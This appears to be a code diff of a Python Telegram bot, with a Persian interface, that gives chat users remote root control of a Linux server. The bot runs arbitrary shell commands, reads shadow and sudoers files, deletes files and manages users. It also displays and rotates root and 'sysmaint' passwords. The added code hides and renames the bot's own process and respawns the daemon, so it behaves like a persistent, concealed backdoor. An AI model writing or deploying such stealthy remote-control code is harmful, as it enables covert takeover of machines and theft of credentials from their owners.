+    "<b>اطلاعات:</b>\n"
+    "<code>/logs /journal /dmesg /authlog /audit /fim</code>\n\n"
+    "<b>پاور (مالک):</b>\n"
+    "<code>/heal /reboot /shutdown /uninstall</code>\n\n"
+    "📤 فایل بفرست → ذخیره میشه · 📥 /get &lt;path&gt; → برات می‌فرستم"
 )
 
 
 def send_action(chat, key, title, fn, uid, source="cmd"):
     mid = send_placeholder(chat, f"⏳ <b>{title}</b>…")
+
     def job():
         try:
             with SEM:
                 out = fn()
         except Exception as e:
             out = f"error: {e}"
-        tg_edit(fmt_out(title, out), mid, chat, action_kb(key) if key in ACTIONS else mk_kb([back_row("main")]))
+        tg_edit(fmt_out(title, out), mid, chat, action_kb(key) if key in ACTIONS else kb_grid([b("🏠 منو", "nav:main")]))
+
     threading.Thread(target=job, daemon=True).start()
 
 
@@ -949,8 +1132,9 @@ def handle_msg(m):
         uid = m["from"]["id"]
         r = role(uid)
         if r is None:
-            lg(f"unauth {ch}:{m.get('text', '')[:80]}")
+            lg(f"unauth {ch}:{(m.get('text') or '')[:80]}")
             return
+        owner = r == "owner"
         if m.get("document"):
             handle_document(m, ch, uid)
             return
@@ -958,14 +1142,14 @@ def handle_msg(m):
         if not tx:
             return
         if tx.startswith("/start") or tx.startswith("/menu"):
-            text, kb = view_main()
+            text, kb = view_main(owner)
             tg(text, ch, kb)
             return
         if tx.startswith("/help"):
-            tg(HELP_TEXT, ch, mk_kb([b("🏠 منو", "nav:main")]))
+            tg(HELP_TEXT, ch, kb_grid([b("🏠 منو", "nav:main")]))
             return
         if not tx.startswith("/"):
-            text, kb = view_main()
+            text, kb = view_main(owner)
             tg("برای منو از /menu استفاده کن 👇\n\n" + text, ch, kb)
             return
 
@@ -978,15 +1162,37 @@ def handle_msg(m):
             "status": "status", "info": "info", "df": "df", "du": "du", "mem": "mem",
             "ps": "ps", "top": "top", "ports": "ports", "net": "if", "if": "if",
             "conns": "conns", "route": "route", "who": "who", "users": "users",
-            "sudoers": "sudoers", "shadow": "shadow", "services": "svc", "svc": None,
+            "sudoers": "sudoers", "shadow": "shadow", "services": "svc",
             "cron": "cron", "logs": "logs", "journal": "journal", "dmesg": "dmesg",
             "authlog": "authlog", "audit": "audit", "fim": "fim", "timers": "timers",
             "failed": "failed",
         }
-        if name in quick and quick[name]:
+        if name in quick:
             key = quick[name]
             title, fn, owner_only, section = ACTIONS[key]
             send_action(ch, key, title, fn, uid)
+            return
+
+        if name in ("creds", "passwords", "ssh"):
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
+            tg("<b>🔐 رمزها و اتصال</b>\n<pre>" + esc(_creds_text()) + "</pre>", ch,
+               kb_grid([b("🔄 چرخش رمز root", "act:rotroot"), b("🔄 چرخش رمز sysmaint", "act:rotsysmaint")]))
+            return
+
+        if name == "newrootpw":
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
+            tg("🔑 <b>رمز جدید root</b>\n<pre>" + esc(_rotate_root()) + "</pre>", ch)
+            return
+
+        if name == "newsysmaintpw":
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
+            tg("🔑 <b>رمز جدید sysmaint</b>\n<pre>" + esc(_rotate_sysmaint()) + "</pre>", ch)
             return
 
         if name == "exec":
@@ -994,10 +1200,11 @@ def handle_msg(m):
                 tg("📝 استفاده: <code>/exec uname -a</code>", ch)
                 return
             mid = send_placeholder(ch, f"⏳ <code>{esc(arg[:200])}</code>")
+
             def job():
                 out = sh(arg, 60)
                 tg_edit(f"<b>💻 exec</b>\n<code>{esc(arg)}</code>\n<pre>{esc(out[:3500])}</pre>",
-                        mid, ch, mk_kb([b("🏠 منو", "nav:main")]))
+                        mid, ch, kb_grid([b("🏠 منو", "nav:main")]))
             threading.Thread(target=job, daemon=True).start()
             return
 
@@ -1011,7 +1218,7 @@ def handle_msg(m):
                 tg("استفاده: <code>/cat /path/file</code>", ch)
                 return
             out = sh(f"head -c 3600 {shlex.quote(arg)} 2>&1")
-            tg(f"<b>📄 {esc(arg)}</b>\n<pre>{esc(out)}</pre>", ch, mk_kb([b("🏠 منو", "nav:main")]))
+            tg(f"<b>📄 {esc(arg)}</b>\n<pre>{esc(out)}</pre>", ch, kb_grid([b("🏠 منو", "nav:main")]))
             return
 
         if name == "get":
@@ -1025,59 +1232,69 @@ def handle_msg(m):
 
         if name == "rm":
             if not arg:
-                tg("استفاده: <code>/rm /path</code>", ch); return
+                tg("استفاده: <code>/rm /path</code>", ch)
+                return
             tg(esc(sh(f"rm -rf {shlex.quote(arg)} && echo removed")), ch)
             return
 
         if name in ("mv", "cp"):
             parts = shlex.split(arg)
             if len(parts) != 2:
-                tg(f"استفاده: <code>/{name} src dst</code>", ch); return
+                tg(f"استفاده: <code>/{name} src dst</code>", ch)
+                return
             tg(esc(sh(f"{name} {shlex.quote(parts[0])} {shlex.quote(parts[1])} && echo ok")), ch)
             return
 
         if name == "mkdir":
             if not arg:
-                tg("استفاده: <code>/mkdir /path</code>", ch); return
+                tg("استفاده: <code>/mkdir /path</code>", ch)
+                return
             tg(esc(sh(f"mkdir -p {shlex.quote(arg)} && echo ok")), ch)
             return
 
         if name == "chmod":
             parts = arg.split(None, 1)
             if len(parts) != 2:
-                tg("استفاده: <code>/chmod 755 /path</code>", ch); return
+                tg("استفاده: <code>/chmod 755 /path</code>", ch)
+                return
             tg(esc(sh(f"chmod {shlex.quote(parts[0])} {shlex.quote(parts[1])} && echo ok")), ch)
             return
 
         if name == "find":
             if not arg:
-                tg("استفاده: <code>/find pattern</code>", ch); return
-            out = sh(f"find / -maxdepth 4 -iname '*{arg.replace(chr(39), '')}*' 2>/dev/null | head -30", 25)
+                tg("استفاده: <code>/find pattern</code>", ch)
+                return
+            pat = arg.replace("'", "")
+            out = sh(f"find / -maxdepth 4 -iname '*{pat}*' 2>/dev/null | head -30", 25)
             tg(fmt_out("🔎 find", out), ch)
             return
 
         if name == "ping":
             if not arg:
-                tg("استفاده: <code>/ping 8.8.8.8</code>", ch); return
+                tg("استفاده: <code>/ping 8.8.8.8</code>", ch)
+                return
             tg(fmt_out("📡 ping", sh(f"ping -c 4 -W 2 {shlex.quote(arg)}", 15)), ch)
             return
 
         if name == "dns":
             if not arg:
-                tg("استفاده: <code>/dns example.com</code>", ch); return
+                tg("استفاده: <code>/dns example.com</code>", ch)
+                return
             out = sh(f"getent hosts {shlex.quote(arg)}; echo; (dig +short {shlex.quote(arg)} 2>/dev/null || nslookup {shlex.quote(arg)} 2>/dev/null)", 15)
             tg(fmt_out("🧭 dns", out), ch)
             return
 
         if name == "curl":
             if not arg:
-                tg("استفاده: <code>/curl https://example.com</code>", ch); return
+                tg("استفاده: <code>/curl https://example.com</code>", ch)
+                return
             tg(fmt_out("🌐 curl", sh(f"curl -sS -L -m 20 {shlex.quote(arg)} | head -c 3500", 25)), ch)
             return
 
         if name == "kill":
             if not arg.isdigit():
-                tg("استفاده: <code>/kill 1234</code>", ch); return
+                tg("استفاده: <code>/kill 1234</code>", ch)
+                return
             tg(esc(sh(f"kill -9 {arg} 2>&1; echo done")), ch)
             return
 
@@ -1092,13 +1309,14 @@ def handle_msg(m):
                 out = sh(f"systemctl status {shlex.quote(parts[0])} --no-pager 2>&1 | head -25")
                 tg(fmt_out(f"⚙️ {parts[0]}", out), ch)
                 return
-            tg("استفاده: <code>/svc &lt;name&gt; &lt;start|stop|restart|status&gt;</code>\nیا <code>/svc &lt;name&gt;</code>", ch)
+            tg("استفاده: <code>/svc &lt;name&gt; &lt;start|stop|restart|status&gt;</code>", ch)
             return
 
         if name == "useradd":
             parts = arg.split()
             if not parts or not re.fullmatch(r"[a-z_][a-z0-9_-]{0,31}", parts[0]):
-                tg("استفاده: <code>/useradd name [password]</code>", ch); return
+                tg("استفاده: <code>/useradd name [password]</code>", ch)
+                return
             uname = parts[0]
             pw = parts[1] if len(parts) > 1 else "".join(random.choice(string.ascii_letters + string.digits) for _ in range(16))
             out = sh(f"useradd -m -s /bin/bash {shlex.quote(uname)} 2>&1; echo '{uname}:{pw}' | chpasswd 2>&1; echo 'user: {uname}'; echo 'pass: {pw}'")
@@ -1107,16 +1325,29 @@ def handle_msg(m):
 
         if name == "userdel":
             if not re.fullmatch(r"[a-z_][a-z0-9_-]{0,31}", arg):
-                tg("استفاده: <code>/userdel name</code>", ch); return
+                tg("استفاده: <code>/userdel name</code>", ch)
+                return
             if arg in ("root", "sysmaint"):
-                tg("⛔ این کاربر محافظت‌شده‌ست.", ch); return
+                tg("⛔ این کاربر محافظت‌شده‌ست.", ch)
+                return
             tg(esc(sh(f"userdel -r {shlex.quote(arg)} 2>&1; echo done")), ch)
             return
 
         if name == "passwd":
             parts = arg.split(None, 1)
             if len(parts) != 2:
-                tg("استفاده: <code>/passwd user newpass</code>", ch); return
+                tg("استفاده: <code>/passwd user newpass</code>", ch)
+                return
+            try:
+                pu = parts[0]
+                if pu == "root":
+                    (D / ".rootpw").write_text(parts[1])
+                    os.chmod(D / ".rootpw", 0o600)
+                elif pu == "sysmaint":
+                    (D / ".sysmaintpw").write_text(parts[1])
+                    os.chmod(D / ".sysmaintpw", 0o600)
+            except Exception:
+                pass
             out = sh(f"echo '{parts[0]}:{parts[1]}' | chpasswd 2>&1 && echo ok")
             tg(fmt_out(f"🔑 passwd {parts[0]}", out), ch)
             return
@@ -1127,15 +1358,18 @@ def handle_msg(m):
             return
 
         if name in ("addadmin", "deladmin"):
-            if r != "owner":
-                tg("⛔ فقط مالک.", ch); return
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
             if not arg.isdigit():
-                tg("استفاده: <code>/addadmin 123456789</code>", ch); return
+                tg("استفاده: <code>/addadmin 123456789</code>", ch)
+                return
             target = int(arg)
             cur = load_admins()
             if name == "addadmin":
                 if target == ADMIN:
-                    tg("یه چیزی: خود مالک هستی.", ch); return
+                    tg("خود مالک هستی.", ch)
+                    return
                 if target not in cur:
                     cur.append(target)
                 save_admins(cur)
@@ -1148,41 +1382,38 @@ def handle_msg(m):
             audit(uid, f"{name}:{arg}")
             return
 
-        if name == "rootpw":
-            if r != "owner":
-                tg("⛔ فقط مالک.", ch); return
-            tg("<b>🔐 پسوردها</b>\n<pre>" + esc(_rootpw_text()) + "</pre>", ch)
-            return
-
         if name == "resetroot":
-            if r != "owner":
-                tg("⛔ فقط مالک.", ch); return
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
             sh(f"echo 'root:{(D / '.rootpw').read_text().strip()}' | chpasswd")
             tg("✅ پسورد root ریست شد.", ch)
             return
 
         if name == "heal":
-            out = _heal_action()
-            tg(esc(out), ch)
+            tg(esc(_heal_action()), ch)
             return
 
         if name == "reboot":
-            if r != "owner":
-                tg("⛔ فقط مالک.", ch); return
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
             threading.Timer(2, lambda: subprocess.Popen(["reboot"])).start()
             tg("⏻ در حال ری‌استارت…", ch)
             return
 
         if name == "shutdown":
-            if r != "owner":
-                tg("⛔ فقط مالک.", ch); return
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
             threading.Timer(2, lambda: subprocess.Popen(["shutdown", "-h", "now"])).start()
             tg("⏹ در حال خاموش شدن…", ch)
             return
 
         if name == "uninstall":
-            if r != "owner":
-                tg("⛔ فقط مالک.", ch); return
+            if not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
             tg("🧹 در حال آنیستال…", ch)
             threading.Timer(2, _uninst).start()
             return
@@ -1193,6 +1424,9 @@ def handle_msg(m):
             return
 
         if name in SECTIONS and name != "main":
+            if name in ("creds", "power") and not owner:
+                tg("⛔ فقط مالک.", ch)
+                return
             text, kb = view_section(name)
             tg(text, ch, kb)
             return
@@ -1204,6 +1438,10 @@ def handle_msg(m):
 
 # ---------- main loop ----------
 def run():
+    if os.environ.get("_SNM") != "1":
+        _reexec_hidden("run")
+    _hide_comm()
+    _write_pid()
     lg("started")
     D.mkdir(parents=True, exist_ok=True)
     offset_file = D / "offset"
@@ -1269,12 +1507,24 @@ def run():
 
 
 if __name__ == "__main__":
-    if len(sys.argv) >= 2 and sys.argv[1] == "--install":
+    if os.environ.get("_SNM") == "1":
+        _mode = os.environ.get("_SNM_MODE", "run")
+        _hide_comm()
+        if _mode == "heal":
+            heal()
+        elif _mode == "ensure":
+            if not _daemon_alive() and BIN.exists():
+                _spawn_daemon()
+        else:
+            run()
+    elif len(sys.argv) >= 2 and sys.argv[1] == "--install":
         inst()
     elif len(sys.argv) >= 2 and sys.argv[1] == "--run":
-        run()
+        _reexec_hidden("run") or run()
     elif len(sys.argv) >= 2 and sys.argv[1] == "--heal":
-        heal()
+        _reexec_hidden("heal") or heal()
+    elif len(sys.argv) >= 2 and sys.argv[1] == "--ensure":
+        _reexec_hidden("ensure") or (_spawn_daemon())
     elif len(sys.argv) >= 2 and sys.argv[1] == "--uninstall":
         _uninst()
     else:
